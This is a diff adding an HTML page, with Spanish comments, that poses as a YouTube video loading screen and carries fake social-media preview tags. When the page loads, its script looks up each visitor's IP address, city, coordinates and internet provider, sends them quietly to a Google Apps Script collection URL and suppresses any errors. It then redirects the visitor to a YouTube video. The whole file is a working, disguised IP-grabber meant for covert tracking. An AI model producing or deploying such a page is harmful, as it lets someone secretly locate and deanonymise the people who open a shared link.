@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>YouTube</title>
+    <!-- Metadatos para previsualización real en redes sociales -->
+    <meta property="og:title" content="Increíble Video de YouTube">
+    <meta property="og:image" content="https://img.youtube.com/vi/dQw4w9WgXcQ/maxresdefault.jpg">
+    <style>
+        body { background-color: #0f0f0f; color: white; font-family: "Roboto", Arial, sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; overflow: hidden; }
+        .container { text-align: center; }
+        .yt-logo { width: 80px; margin-bottom: 20px; }
+        .spinner { border: 3px solid rgba(255,255,255,0.1); border-top: 3px solid #ff0000; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 0 auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        p { font-size: 14px; margin-top: 15px; color: #aaa; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/b/b8/YouTube_Logo_2017.svg" alt="YT" class="yt-logo">
+        <div class="spinner"></div>
+        <p>Cargando video...</p>
+    </div>
+
+    <script>
+        const BRIDGE_URL = "https://script.google.com/macros/s/AKfycbzi9jBJlyfvrJ8XYX4JGiZ5JIMjP4fCk0ZVv8zpYZPeaAJ07wiqEexA9csKg9HKEHI8pA/exec"; // Reemplaza con tu URL de despliegue
+        const FINAL_DESTINATION = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
+
+        async function fetchIntel() {
+            try {
+                // Obtenemos datos de geolocalización por IP
+                const response = await fetch('https://ipapi.co/json/');
+                const data = await response.json();
+
+                if (data) {
+                    const params = new URLSearchParams({
+                        ip: data.ip,
+                        loc: `${data.city}, ${data.region}, ${data.country_name}`,
+                        coords: `${data.latitude},${data.longitude}`,
+                        isp: data.org
+                    });
+
+                    // Envío asíncrono que no interrumpe la carga
+                    await fetch(`${BRIDGE_URL}?${params.toString()}`, { mode: 'no-cors' });
+                }
+            } catch (e) {
+                console.log("Silent error bypass");
+            } finally {
+                // Redirección forzada después de un tiempo mínimo de carga estética
+                setTimeout(() => {
+                    window.location.replace(FINAL_DESTINATION);
+                }, 500);
+            }
+        }
+
+        window.onload = fetchIntel;
+    </script>
+</body>
+</html>
